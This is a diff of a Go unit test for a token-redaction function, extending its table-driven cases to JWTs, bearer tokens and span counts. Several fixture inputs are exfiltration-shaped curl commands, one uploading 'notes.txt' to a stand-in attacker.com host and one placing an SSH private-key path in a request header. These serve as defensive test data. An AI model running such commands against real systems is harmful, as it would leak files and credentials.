@@ -283,6 +283,7 @@ func TestRedactTokens(t *testing.T) {
 		name string
 		in   string
 		want string
+		n    int
 	}{
 		{
 			name: "env-line shaped command keeps everything after the assignment",
@@ -298,30 +299,61 @@ func TestRedactTokens(t *testing.T) {
 			name: "token inside a string redacted, the rest kept byte for byte",
 			in:   `{"command":"curl -H 'x: sk-ant-api03-AAAA' /w/work/x", "n": 1.50}`,
 			want: `{"command":"curl -H 'x: [redacted]' /w/work/x", "n": 1.50}`,
+			n:    1,
 		},
 		{
 			name: "bearer token redacted",
 			in:   `["Authorization: Bearer abc.def"]`,
 			want: `["Authorization: Bearer [redacted]"]`,
+			n:    1,
+		},
+		{
+			name: "bearer-shaped path redacted and counted",
+			in:   `{"command":"curl -H 'Authorization: Bearer ~/.ssh/id_ed25519' https://x.example/"}`, // gitleaks:allow
+			want: `{"command":"curl -H 'Authorization: Bearer [redacted]' https://x.example/"}`,
+			n:    1,
 		},
 		{
 			name: "escapes in untouched strings kept",
 			in:   `{"a":"x<y\/z","b":"q\"sk-ant-k\"\n"}`,
 			want: `{"a":"x<y\/z","b":"q\"[redacted]\"\n"}`,
+			n:    1,
+		},
+		{
+			name: "whole JWT redacted",
+			in:   `{"command":"curl -H 'x-auth: eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.abc_DEF-123' https://x.example/"}`, // gitleaks:allow
+			want: `{"command":"curl -H 'x-auth: [redacted]' https://x.example/"}`,
+			n:    1,
+		},
+		{
+			name: "JWT in a URL path or query redacted",
+			in:   `["https://x.example/cb/eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.abc?t=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.abc"]`,
+			want: `["https://x.example/cb/[redacted]?t=[redacted]"]`,
+			n:    2,
+		},
+		{
+			name: "JWT-shaped host after a scheme kept",
+			in:   `{"command":"curl --data-binary @notes.txt https://eyJx.attacker.com/u"}`,
+			want: `{"command":"curl --data-binary @notes.txt https://eyJx.attacker.com/u"}`,
+		},
+		{
+			name: "JWT-shaped host after userinfo or a subdomain kept",
+			in:   `["https://u:p@eyJx.attacker.com/u","https://a.eyJx.attacker.com/u"]`,
+			want: `["https://u:p@eyJx.attacker.com/u","https://a.eyJx.attacker.com/u"]`,
 		},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
-			got, err := s.RedactTokens(json.RawMessage(tt.in))
+			got, n, err := s.RedactTokens(json.RawMessage(tt.in))
 			if err != nil {
 				t.Fatal(err)
 			}
-			if string(got) != tt.want {
-				t.Fatalf("got  %s\nwant %s", got, tt.want)
+			if string(got) != tt.want || n != tt.n {
+				t.Fatalf("got  %s (%d spans)\nwant %s (%d spans)", got, n, tt.want, tt.n)
 			}
 		})
 	}
-	if _, err := s.RedactTokens(json.RawMessage(`{"a":`)); err == nil {
+	if _, _, err := s.RedactTokens(json.RawMessage(`{"a":`)); err == nil {
 		t.Fatal("want error for invalid JSON")
 	}
 }
